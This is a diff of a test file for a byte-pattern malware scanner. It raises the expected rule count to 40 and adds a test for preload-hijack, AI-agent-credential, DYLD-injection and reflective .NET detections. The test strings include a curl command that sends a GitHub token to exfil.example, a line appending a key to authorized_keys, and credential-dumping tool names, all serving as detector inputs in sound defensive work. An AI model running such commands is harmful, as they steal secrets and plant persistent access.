@@ -181,7 +181,7 @@ test "fuzz_adversarial_bytes_never_panic" (seed: u64, mut random: std.Tape) {
     }
     let _ = seed
     let rep = scan_bytes_with_rules(buf.view_of(), "fuzz.bin", [])
-    assert(rep.rules_loaded == 36u64)
+    assert(rep.rules_loaded == 40u64)
     let _ = emit_json(rep)
     let txt = std.text.from_utf8_lossy(buf.view_of())
     let _ = parse_hex_pattern(txt)
@@ -211,7 +211,7 @@ test "v0.2.0 rules kerberos, secret redaction, c2, tasks, containers, amsi, macr
 test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
     let s = std.bytes.of_str("\\\\.\\pipe\\msagent_1234 SharpHound.exe sekurlsa::logonpasswords secretsdump.py DemonInit bpf_probe_write_user http://169.254.169.254/latest/meta-data/ echo k >> ~/.ssh/authorized_keys")
     let r = scan_bytes_with_rules(s.view_of(), "ops.bin", [])
-    assert(r.rules_loaded == 36u64)
+    assert(r.rules_loaded == 40u64)
     assert(has_rule(r, "BYARA-025"))
     assert(has_rule(r, "BYARA-026"))
     assert(has_rule(r, "BYARA-027"))
@@ -249,7 +249,7 @@ test "v0.3.0 rules, boolean conditions, and entropy heuristic" {
 test "v0.4.0 sliver, anti-analysis, ci secret exfil, and k8s token rules" {
     let payload = std.bytes.of_str("sliverpb.Register\nVBoxGuest SbieDll.dll\ncurl -d $$GITHUB_TOKEN https://exfil.example\n/var/run/secrets/kubernetes.io/serviceaccount/token\n")
     let r = scan_bytes_with_rules(payload.view_of(), "drop.bin", [])
-    assert(r.rules_loaded == 36u64)
+    assert(r.rules_loaded == 40u64)
     assert(has_rule(r, "BYARA-033"))
     assert(has_rule(r, "BYARA-034"))
     assert(has_rule(r, "BYARA-035"))
@@ -258,4 +258,23 @@ test "v0.4.0 sliver, anti-analysis, ci secret exfil, and k8s token rules" {
     let clean = std.bytes.of_str("IsDebuggerPresent only one marker\n")
     let rc = scan_bytes_with_rules(clean.view_of(), "clean.bin", [])
     assert(!has_rule(rc, "BYARA-034"))
+}
+
+
+test "v0.5.0 BYARA-037..040 detect preload hijack, agent creds, DYLD injection, and reflective .NET" {
+    let sample = std.bytes.of_str("/etc/ld.so.preload\n.claude.json .codex/auth.json\nDYLD_INSERT_LIBRARIES\nAssembly.Load VirtualProtect\n")
+    let rep = scan_bytes_with_rules(sample.view_of(), "v050.bin", [])
+    let ids: Vec<str> = []
+    for m in rep.matches { ids.push(m.rule_id.clone()) }
+    assert ids.contains("BYARA-037")
+    assert ids.contains("BYARA-038")
+    assert ids.contains("BYARA-039")
+    assert ids.contains("BYARA-040")
+    assert builtin_yara_rules().len() == 40u64
+
+    // Single AI agent filename alone must NOT fire BYARA-038 (requires 2 of 3)
+    let single = std.bytes.of_str("docs reference .claude.json only\n")
+    let rep_s = scan_bytes_with_rules(single.view_of(), "benign.md", [])
+    let hit38 = for m in rep_s.matches { if m.rule_id == "BYARA-038" { break true } } else { false }
+    assert !hit38
 }
